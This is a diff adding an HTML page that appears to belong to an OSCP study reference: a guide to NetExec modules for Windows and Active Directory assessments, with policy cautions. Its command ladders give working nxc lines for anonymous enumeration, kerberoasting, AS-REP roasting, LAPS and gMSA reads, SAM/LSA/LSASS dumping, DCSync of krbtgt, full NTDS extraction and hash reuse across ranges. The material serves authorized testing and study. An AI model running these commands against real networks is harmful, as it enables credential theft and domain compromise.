@@ -1,0 +1,853 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta content="width=device-width,initial-scale=1" name="viewport">
+<title>NetExec Module Guide</title>
+<meta content="Decision-oriented NetExec module guide covering discovery, prerequisites, credential access, state changes, OSCP cautions, and lsassy" name="description">
+<link href="style.css" rel="stylesheet">
+<link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<link rel="stylesheet" href="study.css">
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a href="lpe-card.html">Host</a><a aria-current="true" href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html" aria-current="page">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="AD pages"><a href="ad.html">Active Directory</a><a href="nxc-modules.html" aria-current="page">NetExec modules</a><a href="identity-workflows.html">Identity workflows</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select id="study-mode-select" disabled><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button type="button" class="btn" id="study-mode-apply" disabled>Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p class="study-mode-status" id="study-mode-status" role="status" aria-live="polite">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" id="study-save-actions" hidden><button class="btn" type="button" id="study-switch-export">Export study recovery</button><button class="btn" type="button" id="study-switch-continue">Continue after export</button><button class="btn" type="button" id="study-switch-cancel">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+<main class="wrap" data-collapse="h2" id="main-content" tabindex="-1"><h1>NetExec module guide</h1>
+<aside class="callout good novice-primer">New to this? <strong>NetExec (<code>nxc</code>) is the swiss-army tool for talking to Windows services</strong> (SMB, LDAP, WinRM, MSSQL, and more) with a credential. Most jobs need no module at all — just <code>nxc smb &lt;host&gt; -u user -p pass</code> and a flag like <code>--shares</code> or <code>--users</code>. Reach for a module only when a flag cannot do it. Start at the <a href="#protocols">protocol use cases</a>; the full module list is the reference below.</aside><p class="lede">Modules extend a protocol with a focused workflow. They are not all equivalent: one may query directory attributes, another may dump LSASS, write a lure into every writable share, inject into a process, or attempt an exploit. Choose by behavior and prerequisite—not because a module appears in <code>-L</code>. Most everyday work needs no module at all: the <a href="#protocols">protocol use cases</a> cover the built-in flags for all ten protocols, and <a href="#all-modules">every module in 1.5.1</a> is listed with its type and prerequisite.</p><p class="chain-link"><strong>A module result is not the end of a chain:</strong> <a href="chains.html#credential-shell">Map credential type to actual access</a>.</p>
+
+
+<div class="hero-meta"><span class="tag core">DISCOVER LOCALLY</span><span class="tag manual">ONE HOST FIRST</span><span class="tag care">FEATURE REVIEW</span></div>
+<div class="callout danger"><strong>OSCP boundary:</strong> OffSec permits tools that do not perform restricted actions and names CrackMapExec in its FAQ, but it also prohibits automatic exploitation, spoofing, and equivalent restricted features inside otherwise permitted tools. NetExec is the maintained successor to CrackMapExec; that relationship is not blanket permission for every NetExec module. Recheck the current Exam Guide and evaluate the exact behavior.</div>
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="nav-what-do-you-need">What do you need?</option><option value="source-choice">Choose by goal and current access</option><option value="dump-ladder">Retained collection catalogue · conditional methods</option><option value="inventory">Module syntax and local inventory START HERE</option><option value="nav-module-or-built-in-option">Module or built-in option?</option><option value="protocols">Protocol use cases NO MODULE NEEDED</option><option value="nav-high-value-discovery-and-enumeration">High-value discovery and enumeration</option><option value="nav-credential-access-modules">Credential-access modules ADMIN / RIGHTS</option><option value="nav-lsassy-under-pressure">lsassy under pressure</option><option value="nav-execution-and-state-changing-modules">Execution and state-changing modules PLAN CLEANUP</option><option value="nav-policy-sensitive-and-prohibited-modules">Policy-sensitive and prohibited modules CLASSIFY THE FUNCTION</option><option value="nav-every-module">Every module in 1.5.1 125 MODULES</option><option value="failure">Failure router</option><option value="nav-primary-sources">Primary sources</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>81</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#source-choice">Choose by goal and current access</a></li><li class="topic-major"><a href="#nav-what-do-you-need">What do you need?</a></li><li class="topic-major"><a href="#dump-ladder">Enumerate → dump ladder DEFAULT ORDER</a></li><li class="topic-minor"><a href="#dump-ladder-unauth">0 · No credential</a></li><li class="topic-minor"><a href="#dump-ladder-user">1 · Domain user</a></li><li class="topic-minor"><a href="#dump-ladder-admin">2 · Local admin on a host CREDENTIAL ACCESS</a></li><li class="topic-minor"><a href="#dump-ladder-dc">3 · Replication rights or DC admin DOMAIN SECRETS</a></li><li class="topic-minor"><a href="#dump-ladder-reuse">4 · Reuse what you dumped</a></li><li class="topic-major"><a href="#inventory">Module syntax and local inventory START HERE</a></li><li class="topic-minor"><a href="#nav-list-and-inspect">List and inspect</a></li><li class="topic-minor"><a href="#nav-run-and-record">Run and record</a></li><li class="topic-major"><a href="#nav-module-or-built-in-option">Module or built-in option?</a></li><li class="topic-major"><a href="#protocols">Protocol use cases NO MODULE NEEDED</a></li><li class="topic-minor"><a href="#proto-auth">Authentication and spraying options LOCKOUT</a></li><li class="topic-minor"><a href="#proto-output">Output, database and logs</a></li><li class="topic-minor"><a href="#proto-smb">SMB nxc smb</a></li><li class="topic-minor"><a href="#proto-ldap">LDAP nxc ldap</a></li><li class="topic-minor"><a href="#proto-winrm">WinRM nxc winrm</a></li><li class="topic-minor"><a href="#proto-mssql">MSSQL nxc mssql</a></li><li class="topic-minor"><a href="#proto-ssh">SSH nxc ssh</a></li><li class="topic-minor"><a href="#proto-wmi">WMI nxc wmi</a></li><li class="topic-minor"><a href="#proto-rdp">RDP nxc rdp</a></li><li class="topic-minor"><a href="#proto-ftp">FTP nxc ftp</a></li><li class="topic-minor"><a href="#proto-vnc">VNC nxc vnc</a></li><li class="topic-minor"><a href="#proto-nfs">NFS nxc nfs</a></li><li class="topic-major"><a href="#nav-high-value-discovery-and-enumeration">High-value discovery and enumeration</a></li><li class="topic-minor"><a href="#nav-runasppl-uac">runasppl / uacACTIVE CHECK</a></li><li class="topic-minor"><a href="#nav-enum-av">enum_avQUERY</a></li><li class="topic-minor"><a href="#nav-spider-plus">spider_plusQUERY FIRST</a></li><li class="topic-minor"><a href="#nav-gpp-password-gpp-autologin">gpp_password / gpp_autologin / gpp_privilegesSYSVOL QUERY</a></li><li class="topic-minor"><a href="#nav-get-desc-users">get-desc-users / user-desc / get-info-users / get-userPassword / get-unixUserPasswordLDAP</a></li><li class="topic-minor"><a href="#nav-daclread">daclreadACL READ</a></li><li class="topic-minor"><a href="#nav-enum-trusts-enum-dns-subnets">get-network / subnets / enum_dnsMAP</a></li><li class="topic-minor"><a href="#nav-pso-maq">pso / maqPOLICY</a></li><li class="topic-minor"><a href="#nav-webdav-spooler">webdav / spoolerACTIVE PRECONDITION CHECK</a></li><li class="topic-minor"><a href="#nav-adcs-certipy-find-enum-ca">adcs / certipy-find / enum_caAD CS QUERY</a></li><li class="topic-minor"><a href="#nav-ldap-lookups">whoami / groupmembership / find-computer / dump-computers / obsoleteLDAP</a></li><li class="topic-minor"><a href="#nav-host-config-checks">install_elevated / reg-query / ntlmv1 / wcc / bitlocker / lockscreendoorsADMIN CHECK</a></li><li class="topic-minor"><a href="#nav-pivot-discovery">ioxidresolver / enum_interfaces / get_netconnections / test_connectionPIVOT MAP</a></li><li class="topic-minor"><a href="#nav-presence">presenceADMIN QUERY</a></li><li class="topic-minor"><a href="#nav-infra-role-checks">sccm / sccm-recon6 / entra-id / hyperv-host / dns-nonsecure / badsuccessorROLE MAP</a></li><li class="topic-minor"><a href="#nav-mssql-enum">enum_impersonate / enum_logins / enum_linksSQL QUERY</a></li><li class="topic-major"><a href="#nav-credential-access-modules">Credential-access modules ADMIN / RIGHTS</a></li><li class="topic-minor"><a href="#nav-lsassy">lsassyLSASS</a></li><li class="topic-minor"><a href="#nav-nanodump-handlekatz-procdump">nanodump / handlekatz / procdumpLSASS</a></li><li class="topic-minor"><a href="#nav-laps">lapsSECRET READ</a></li><li class="topic-minor"><a href="#nav-winscp-putty-rdcman-mremoteng">winscp / putty / rdcman / mremotengAPP SECRETS</a></li><li class="topic-minor"><a href="#nav-wifi-veeam-sccm">wifi / veeam / msolSERVICE SECRETS</a></li><li class="topic-minor"><a href="#nav-notepad-notepad-teams-localdb-firefox">notepad / notepad++ / teams_localdb / recent_files / recyclebin / snippedUSER DATA</a></li><li class="topic-minor"><a href="#nav-keepass-discover-keepass-trigger">keepass_discover / keepass_triggerCREDENTIAL · CHANGE</a></li><li class="topic-minor"><a href="#nav-backup-operator">backup_operatorBACKUP OPERATORS · WRITES</a></li><li class="topic-minor"><a href="#backup-operator-chain-review">Reviewed-lab reference: full backup_operator chain</a></li><li class="topic-minor"><a href="#nav-ntds-dump-raw-ntdsutil">ntdsutil / ntds-dump-rawDC FILES</a></li><li class="topic-minor"><a href="#nav-host-secrets">reg-winlogon / powershell_history / iis / eventlog_creds / security-questionsHOST SECRETS</a></li><li class="topic-minor"><a href="#nav-mobaxterm-vnc-aws">mobaxterm / vnc / aws-credentialsAPP SECRETS</a></li><li class="topic-minor"><a href="#nav-timeroast">timeroastROAST</a></li><li class="topic-minor"><a href="#nav-dpapi-hash-wam">dpapi_hash / wamUSER SECRETS</a></li><li class="topic-minor"><a href="#nav-hash-spider-masky">hash_spider / maskyAUTOMATED · LEAVE OFF</a></li><li class="topic-major"><a href="#nav-lsassy-under-pressure">lsassy under pressure</a></li><li class="topic-minor"><a href="#nav-run-deliberately">Run deliberately</a></li><li class="topic-minor"><a href="#nav-interpret-the-result">Interpret the result</a></li><li class="topic-major"><a href="#nav-execution-and-state-changing-modules">Execution and state-changing modules PLAN CLEANUP</a></li><li class="topic-minor"><a href="#nav-pi">piPROCESS INJECTION</a></li><li class="topic-minor"><a href="#nav-schtask-as">schtask_asTASK</a></li><li class="topic-minor"><a href="#nav-pre2k">pre2kAUTH TRIGGER</a></li><li class="topic-minor"><a href="#nav-mssql-priv">mssql_privPROHIBITED ACTION OPTION</a></li><li class="topic-minor"><a href="#nav-add-computer-change-password">add-computer / change-passwordAD OBJECT CHANGE</a></li><li class="topic-minor"><a href="#nav-rdp-remote-uac-wdigest">rdp / shadowrdp / remote-uac / wdigestCONFIG CHANGE</a></li><li class="topic-minor"><a href="#nav-impersonate">impersonateTOKEN · UPLOAD</a></li><li class="topic-minor"><a href="#nav-mssql-exec">enable_cmdshell / link_enable_cmdshell / link_xpcmd / exec_on_linkSQL CONFIG · EXEC</a></li><li class="topic-major"><a href="#nav-policy-sensitive-and-prohibited-modules">Policy-sensitive and prohibited modules CLASSIFY THE FUNCTION</a></li><li class="topic-minor"><a href="#nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce">coerce_plus / mssql_coerceCHECK / AUTH TRIGGER</a></li><li class="topic-minor"><a href="#nav-slinky-scuffy-drop-sc">slinky / scuffy / drop-sc / drop-library-msAUTH TRIGGER · WRITES</a></li><li class="topic-minor"><a href="#nav-ms17-010-smbghost">ms17-010 / smbghostACTIVE CHECK</a></li><li class="topic-minor"><a href="#nav-zerologon-nopac-printnightmare">zerologon / nopac / printnightmareACTIVE CHECK</a></li><li class="topic-minor"><a href="#nav-met-inject-empire-exec-web-delivery">met_inject / empire_exec / web_deliveryFRAMEWORK LIMITS</a></li><li class="topic-minor"><a href="#nav-remove-mic-ntlm-reflection">remove-mic / ntlm_reflectionACTIVE CHECK</a></li><li class="topic-minor"><a href="#nav-raisechild">raisechildAUTOMATED CHAIN · LEAVE OFF</a></li><li class="topic-major"><a href="#nav-every-module">Every module in 1.5.1 125 MODULES</a></li><li class="topic-major"><a href="#failure">Failure router</a></li><li class="topic-major"><a href="#nav-primary-sources">Primary sources</a></li></ul></nav><p class="topic-empty" hidden>No matching titles. Use Search site to search inside the notes.</p></details><h2 id="nav-what-do-you-need">What do you need?</h2>
+<div role="group" aria-label="Choose a NetExec module need" class="state-grid">
+<a class="state-card urgent" href="#source-choice"><b>Choose a source by purpose</b><span>Current access, needed material and one verified next capability.</span></a>
+<a class="state-card" href="#protocols"><b>Use a built-in flag</b><span>SMB, LDAP, WinRM, MSSQL, SSH, WMI, RDP, FTP, VNC, NFS.</span></a>
+<a class="state-card" href="#all-modules"><b>Look up any module</b><span>All 1.5.1 modules by type and prerequisite.</span></a>
+<a class="state-card" href="#inventory"><b>See what is installed</b><span>List modules for the exact protocol and build.</span></a>
+<a class="state-card" href="#catalog"><b>Gather one missing fact</b><span>Choose a bounded enumeration module.</span></a>
+<a class="state-card" href="#lsassy"><b>Recover credentials</b><span>Prove privilege, artifacts, and need first.</span></a>
+<a class="state-card" href="#state-changing"><b>Execute or change state</b><span>Use an explicit action and cleanup plan.</span></a>
+<a class="state-card" href="#restricted"><b>Coerce or exploit</b><span>Stop and check the policy boundary.</span></a>
+<a class="state-card" href="#failure"><b>Module failed</b><span>Route by authentication, privilege, dependency, or artifact.</span></a>
+</div>
+<div class="attention-grid">
+<div class="attention-card go"><strong>1 · Inventory</strong><p><code>nxc PROTO -L</code> is authoritative for the installed build.</p></div>
+<div class="attention-card"><strong>2 · Inspect</strong><p>Read <code>--options</code>, required privileges, output location, writes, and cleanup.</p></div>
+<div class="attention-card"><strong>3 · Bound</strong><p>Run one module against one host with one known credential first.</p></div>
+<div class="attention-card stop"><strong>4 · Stop</strong><p>Do not cross into automated exploitation, spoofing, poisoning, or unjustified state changes.</p></div>
+</div>
+<h2 id="source-choice">Choose by goal and current access</h2><p class="note"><strong>Inventory → unanswered question → source → one method → verify.</strong> Use the <a href="credential-workflows.html#source-choice">shared source workflow</a> and <a href="creds-card.html#source-choice">quick selector</a>. Collection methods below are alternatives, not a sequence to run on every host.</p><div class="table-wrap"><table><caption>Select the source before a module</caption><thead><tr><th scope="col">Current evidence</th><th scope="col">Next route</th></tr></thead><tbody><tr><td>Known management access</td><td><a href="enumeration.html#shell">Local identity/services/process context</a>, then <a href="credential-workflows.html#live-session-context">caller and session assessment</a>.</td></tr><tr><td>Readable app/user source or historical backup</td><td><a href="credential-workflows.html#artifact-inspection">Format inspection</a> or <a href="credential-workflows.html#historical-stores">matching-hive recovery</a>.</td></tr><tr><td>Directory-user access</td><td><a href="ad.html#ad-collection">Directory-first collection</a>; selected shares and effective rights. Secret reads and ticket requests are conditional follow-ups.</td></tr><tr><td>Domain account/key still needed</td><td><a href="creds-card.html#cc-ntds">Verified replication/backup path</a>; required principal and material, with existing-artifact reuse first.</td></tr></tbody></table></div><p class="note">Track failures across tools. Use associated credential pairs; separately justify any new <a href="credential-workflows.html#reuse-hypothesis">reuse hypothesis</a>. An unchanged blocked LSASS method does not justify collecting every other store. <a href="credential-workflows.html#objective-recheck">Stop when no remaining objective needs more material.</a></p><details class="recipe-variants" id="reference-dump-catalogue"><summary>Retained enumeration and collection catalogue · conditional methods</summary><div class="variant-body"><p class="note"><strong>Reference context:</strong> the retained “DEFAULT ORDER” label below describes the older catalogue. Use the source selector above for current workflow order. Move session checks before any LSASS choice; scope host collection separately from directory collection. The listed SAM, LSASS, DPAPI and NTDS commands are conditional alternatives. Choose a required domain principal; krbtgt is conditional on its actual purpose.</p>
+<details class="recipe-variants" id="earlier-ladder-shortcut" data-topic-aliases=""><summary>Earlier catalogue shortcut · conditional reference</summary><div class="variant-body"><div class="state-grid"><a class="state-card" href="#dump-ladder"><b>Enumerate, then dump</b><span>The default nxc order from no credential to NTDS.</span></a></div></div></details>
+<h2 id="dump-ladder">Conditional source and method reference</h2><p class="note">Choose the unanswered question, caller/process context and required material from <a href="credential-workflows.html#source-choice">source selection</a>. Use the observed <a href="#protocols">protocol operation</a>; refresh <a href="credential-workflows.html#identity-handoff">affected capabilities</a> and stop when no objective needs another collection.</p>
+<details class="recipe-variants" id="earlier-ladder-label" data-topic-aliases=""><summary>Earlier catalogue label · current order is purpose-based</summary><div class="variant-body"><p class="note">Enumerate → dump ladder <span class="tag core">DEFAULT ORDER</span></p></div></details>
+<p class="note">Use the <a href="#source-choice">current source-choice workflow</a> for order. This retained catalogue is conditional; assess sessions before acquisition and select one required account/material.</p>
+
+<details class="recipe-variants" id="earlier-ladder-convention" data-topic-aliases=""><summary>Earlier tool/refresh convention · use current source and capability checks</summary><div class="variant-body"><p class="note">Use NetExec from Kali by default for enumeration and credential dumping. Climb one rung at a time, and re-enumerate whenever you get a new credential or hash. Every flag below was checked against Kali's nxc 1.5.1. Built-in options come before modules.</p></div></details>
+
+<div class="stack">
+<div class="panel">
+<h3 id="dump-ladder-unauth">0 · No credential</h3>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$RANGE"                                   # OS, domain, signing, SMBv1
+nxc smb "$DC" -u '' -p '' --shares --pass-pol --users
+nxc smb "$DC" -u 'guest' -p '' --shares --rid-brute
+nxc smb "$DC" --generate-hosts-file hosts</code></pre>
+</div>
+<div class="panel">
+<h3 id="dump-ladder-user">1 · Domain user</h3><p class="note">For graph collection begin with <a href="ad.html#ad-collection">directory relationships</a>; omitted host/session edges remain unmeasured. Scope any host follow-up and keep roast/managed-secret reads separate from inventory.</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb   "$RANGE" -u "$U" -p "$P" --shares --log smb-$U.log
+nxc winrm "$RANGE" -u "$U" -p "$P"                  # (Pwn3d!) = WinRM shell → Evil-WinRM
+nxc ldap "$DC" -u "$U" -p "$P" --users --groups --pass-pol
+nxc ldap "$DC" -u "$U" -p "$P" -M get-desc-users
+nxc ldap "$DC" -u "$U" -p "$P" --asreproast asrep.txt
+nxc ldap "$DC" -u "$U" -p "$P" --kerberoasting kerb.txt
+nxc ldap "$DC" -u "$U" -p "$P" --gmsa
+nxc ldap "$DC" -u "$U" -p "$P" -M laps
+nxc smb  "$DC" -u "$U" -p "$P" -M gpp_password
+nxc ldap "$DC" -u "$U" -p "$P" --bloodhound --collection All --dns-server "$DC"</code></pre>
+</div>
+<div class="panel">
+<h3 id="dump-ladder-admin">2 · Local admin on a host <span class="tag care">CREDENTIAL ACCESS</span></h3><p class="note">Choose <a href="credential-workflows.html#source-choice">one source for the goal</a>; inspect service/session context before an LSASS method. SAM, LSA and DPAPI answer different questions. Verify the remote caller separately from a local elevated process.</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Only on hosts that showed (Pwn3d!); add --local-auth for a local account
+nxc smb "$IP" -u "$U" -p "$P" --sam --lsa          # registry hives (default regdump)
+nxc smb "$IP" -u "$U" -p "$P" -M lsassy            # LSASS: live logons and tickets
+nxc smb "$IP" -u "$U" -p "$P" --dpapi              # saved credentials, vaults
+nxc smb "$IP" -u "$U" -p "$P" --loggedon-users     # who is worth the LSASS read
+# WinRM-only admin path (no SMB admin):
+nxc winrm "$IP" -u "$U" -p "$P" --sam --lsa</code></pre>
+</div>
+<div class="panel">
+<h3 id="dump-ladder-dc">3 · Replication rights or DC admin <span class="tag care">DOMAIN SECRETS</span></h3><p class="note">Verify the selected replication or snapshot/backup prerequisites. Prefer the required account/key and existing artifacts; krbtgt is conditional on the remaining purpose. A full dump is an alternative only when that scope is needed.</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$DC" -u "$U" -p "$P" --ntds --user krbtgt     # targeted DCSync first
+nxc smb "$DC" -u "$U" -p "$P" --ntds --enabled          # full, enabled accounts only
+nxc smb "$DC" -u "$U" -p "$P" --ntds vss                # fallback when DRSUAPI fails
+nxc smb "$DC" -u "$U" -p "$P" -M ntdsutil               # fallback: ntdsutil IFM copy</code></pre>
+</div>
+</div>
+<div class="panel">
+<h3 id="dump-ladder-reuse">4 · Reuse what you dumped</h3><p class="note">Preserve source, account and realm. Use <a href="credential-workflows.html#reuse-hypothesis">paired validation and bounded reuse hypotheses</a>; stop the attempted path on account lockout and retain failures across tools.</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Local Administrator hash: where else is it valid?
+nxc smb "$RANGE" -u Administrator -H "$NTHASH" --local-auth
+# Paired user/hash lists without spraying (line N ↔ line N)
+nxc smb "$RANGE" -u users.txt -H hashes.txt --no-bruteforce --continue-on-success
+# Everything nxc dumped is also on disk and in its database
+ls ~/.nxc/logs/sam ~/.nxc/logs/lsa ~/.nxc/logs/ntds 2&gt;/dev/null
+nxcdb      # then: proto smb → creds</code></pre>
+</div>
+<div class="callout warn"><strong>Dumping is credential access, not enumeration.</strong> Only climb a rung when you have a reason: you're local admin, the next assigned objective needs that material, and your notes record which host each secret came from. <code>lsassy</code> reads LSASS memory (default method <code>comsvcs</code>) and is the most likely to be caught by AV. If it's blocked, try <code>--sam --lsa</code> or a different method once rather than running every dumper. Have a shell but no reusable credential? Use <a href="penelope.html#pen-creds">Penelope's on-host helpers</a>.</div>
+</div></details><h2 id="inventory">Module syntax and local inventory <span class="tag core">START HERE</span></h2>
+<div class="grid-2">
+<div class="panel">
+<h3 id="nav-list-and-inspect">List and inspect</h3>
+<pre><button class="copy" type="button">copy</button><code>nxc --version
+nxc smb -L | less
+nxc ldap -L | less
+nxc mssql -L | less
+
+nxc smb -M lsassy --options
+nxc ldap -M laps --options</code></pre>
+</div>
+<div class="panel">
+<h3 id="nav-run-and-record">Run and record</h3>
+<pre><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" \
+  -M enum_av --log enum-av-$IP.log
+
+# Module options use KEY=value
+nxc ldap "$DC" -u "$U" -p "$P" \
+  -M laps -o COMPUTER='WS-*' \
+  --log laps-$DC.log</code></pre>
+</div>
+</div>
+<div class="callout warn"><strong>Version drift:</strong> names, categories, defaults, dependencies, and options change. A command below is a recognition aid; confirm it with the installed <code>-L</code> and <code>--options</code>. Do not copy a command from an older CrackMapExec guide without checking current NetExec behavior.</div>
+<h2 id="nav-module-or-built-in-option">Module or built-in option?</h2>
